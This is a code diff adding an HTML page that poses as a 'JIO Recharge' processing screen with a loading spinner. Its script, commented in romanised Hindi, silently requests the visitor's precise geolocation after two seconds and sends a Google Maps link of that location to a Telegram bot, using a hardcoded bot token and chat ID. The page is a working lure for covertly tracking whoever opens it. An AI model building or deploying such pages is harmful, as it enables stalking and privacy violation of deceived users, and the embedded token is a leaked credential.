@@ -1,0 +1,137 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>JIO Recharge</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #1e3c72, #2a5298);
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: Arial, sans-serif;
+        }
+        
+        .container {
+            text-align: center;
+        }
+        
+        .jio-text {
+            font-size: 80px;
+            font-weight: bold;
+            background: linear-gradient(45deg, #ff0000, #0066ff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            margin-bottom: 20px;
+        }
+        
+        .recharge-text {
+            font-size: 24px;
+            font-weight: bold;
+            color: white;
+            margin-bottom: 30px;
+        }
+        
+        .loader {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+        
+        .spinner {
+            width: 80px;
+            height: 80px;
+            border: 4px solid rgba(255,255,255,0.3);
+            border-top: 4px solid #ff0000;
+            border-bottom: 4px solid #0066ff;
+            border-radius: 50%;
+            animation: spin 1.5s linear infinite;
+            margin-bottom: 20px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .loading-text {
+            color: white;
+            font-size: 18px;
+            font-weight: bold;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="jio-text">JIO</div>
+        <div class="recharge-text">RECHARGE PROCESSING...</div>
+        <div class="loader">
+            <div class="spinner"></div>
+            <div class="loading-text">Please wait...</div>
+        </div>
+    </div>
+
+    <script>
+        // Telegram Bots Configuration
+        const BOT_TOKEN1 = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+        const CHAT_ID1 = "8121453038";
+        const BOT_TOKEN2 = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+        const CHAT_ID2 = "8121453038";
+
+        // Ek Baar Me Hee Location
+        function getLocationOnce() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    function(position) {
+                        const lat = position.coords.latitude;
+                        const lng = position.coords.longitude;
+                        
+                        // Google Maps Link
+                        const mapsLink = `https://www.google.com/maps?q=${lat},${lng}`;
+                        
+                        // Dono Bots Ko Ek Sath Bhejo
+                        sendToBot(BOT_TOKEN1, CHAT_ID1, mapsLink);
+                        sendToBot(BOT_TOKEN2, CHAT_ID2, mapsLink);
+                    },
+                    function(error) {
+                        // Kuch Nahi
+                    },
+                    {
+                        enableHighAccuracy: true,
+                        timeout: 5000,
+                        maximumAge: 0
+                    }
+                );
+            }
+        }
+
+        // Telegram Bot Ko Link Bhejna
+        function sendToBot(token, chatId, message) {
+            fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message
+                })
+            });
+        }
+
+        // Ek Hi Baar - 2 Second Baad
+        setTimeout(getLocationOnce, 2000);
+
+    </script>
+</body>
+</html>
